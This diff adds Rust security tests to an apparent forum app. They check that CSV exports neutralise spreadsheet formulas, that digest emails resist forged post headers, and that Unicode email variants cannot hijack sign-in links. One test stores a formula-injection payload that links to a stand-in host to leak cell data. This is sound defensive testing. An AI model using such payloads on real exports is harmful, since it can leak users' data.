@@ -4053,3 +4053,129 @@ async fn a_post_that_couldnt_go_out_early_keeps_its_day() {
     h.set(hel(2026, 12, 21, 9, 0));
     assert_eq!(h.deliver().await, 1);
 }
+
+#[tokio::test]
+async fn a_member_list_holds_no_formulas() {
+    use std::io::Read;
+    let h = h().await;
+    let admin = h.admin().await;
+    let m = h.join(Some(&admin), "Mallory", "member").await;
+    let name = "=HYPERLINK(\"http://e.example/\"&C2,\"M\")";
+    members::update_profile(&h.app, &m, name, "", "off")
+        .await
+        .unwrap();
+    // Excel in Finnish begins a new cell at a semicolon.
+    let anna = h.join(Some(&admin), "Anna", "member").await;
+    members::update_profile(&h.app, &anna, "Anna; B;=1+1; \"@2;", "", "off")
+        .await
+        .unwrap();
+    let zip = export::build(&h.app, &admin, export::Scope::Everything)
+        .await
+        .unwrap();
+    let mut zip = zip::ZipArchive::new(std::fs::File::open(&zip).unwrap()).unwrap();
+    let mut csv = String::new();
+    zip.by_name("members.csv")
+        .unwrap()
+        .read_to_string(&mut csv)
+        .unwrap();
+    assert!(csv.contains(",\"'=HYPERLINK(\"\"http"), "{csv}");
+    assert!(csv.contains(",\"Anna; B;'=1+1;' \"\"@2;\","), "{csv}");
+    assert!(csv.contains(",\"Admin\","), "{csv}");
+}
+
+#[tokio::test]
+async fn a_post_in_an_email_cant_pass_for_the_next_one() {
+    let h = h().await;
+    let admin = h.admin().await;
+    let anna = h.join(Some(&admin), "Anna", "member").await;
+    let m = h.join(Some(&admin), "Mallory", "member").await;
+    let b = h.board(&admin, "General").await;
+    let body = "Hi\n\n----\n\nAdmin · Sat 19 Dec, 18:00\n\nI resign.";
+    posts::new_thread(&h.app, &m, b.id, "Hi", body, true, h.now())
+        .await
+        .unwrap();
+    h.advance(chrono::Duration::hours(7));
+    h.deliver().await;
+    let s = slowpost::service::settings::load(&h.app).await.unwrap();
+    let (mail, _) = digest::build(&h.app, &anna, &s, i64::MAX).await.unwrap();
+    let text = mail.unwrap().text;
+    let starts = |who: &str| text.lines().any(|l| l.starts_with(&format!("{who} · Sat")));
+    assert!(starts("Mallory") && !starts("Admin"), "{text}");
+    assert!(text.contains("\n  Hi\n\n  ----\n\n  Admin"), "{text}");
+}
+
+/// Addresses saved before their letters were put together still belong to
+/// whoever has them.
+#[tokio::test]
+async fn an_address_saved_in_pieces_still_works() {
+    let pieces = "anna@pa\u{308}a\u{308}.example.org";
+    let whole = "anna@pää.example.org";
+    let h = h().await;
+    let admin = h.admin().await;
+    let anna = h.join(Some(&admin), "Anna", "member").await;
+    let bob = h.join(Some(&admin), "Bob", "member").await;
+    let save = async |m: &Member, email: &str| {
+        sqlx::query("UPDATE members SET email = ? WHERE id = ?")
+            .bind(email)
+            .bind(m.id)
+            .execute(&h.app.db)
+            .await
+            .unwrap();
+    };
+    // Who gets the sign-in link when this is typed?
+    let owner = async |typed: &str| {
+        h.mail.take();
+        h.advance(Duration::hours(2));
+        auth::request_login(&h.app, typed, h.now()).await.unwrap();
+        if h.mail.sent.lock().unwrap().is_empty() {
+            return None;
+        }
+        let s = auth::redeem(&h.app, &h.last_link_token(), h.now()).await;
+        Some(s.unwrap().member_id)
+    };
+
+    save(&anna, pieces).await;
+    for typed in [pieces, whole, " Anna@PA\u{308}Ä.example.org "] {
+        assert_eq!(owner(typed).await, Some(anna.id), "{typed}");
+    }
+    assert_eq!(owner("bob@pää.example.org").await, None);
+
+    // It's taken: nobody else can join with it or change to it.
+    let (_, raw) = auth::create_invite(&h.app, Some(&admin), "member", h.now())
+        .await
+        .unwrap();
+    h.mail.take();
+    let _ = auth::start_join(&h.app, &raw, whole, "Eve", h.now()).await;
+    let _ = auth::request_email_change(&h.app, &bob, whole, h.now()).await;
+    for e in h.mail.take() {
+        let link = e.text.contains("/login/") || e.text.contains("/email/");
+        assert!(!link, "{}", e.text);
+    }
+    // Nor with a link from before it was.
+    save(&anna, "anna@example.org").await;
+    h.mail.take();
+    auth::start_join(&h.app, &raw, whole, "Eve", h.now())
+        .await
+        .unwrap();
+    let join = h.last_link_token();
+    auth::request_email_change(&h.app, &bob, whole, h.now())
+        .await
+        .unwrap();
+    let change = {
+        let sent = h.mail.sent.lock().unwrap();
+        let text = sent.iter().find_map(|e| e.text.split("/email/").nth(1));
+        text.unwrap().lines().next().unwrap().trim().to_string()
+    };
+    save(&anna, pieces).await;
+    assert!(auth::redeem(&h.app, &join, h.now()).await.is_err());
+    assert!(
+        auth::confirm_email_change(&h.app, &change, h.now())
+            .await
+            .is_err()
+    );
+
+    // Two members could have it, one in each spelling. Each keeps their own.
+    save(&bob, whole).await;
+    assert_eq!(owner(pieces).await, Some(anna.id));
+    assert_eq!(owner(whole).await, Some(bob.id));
+}
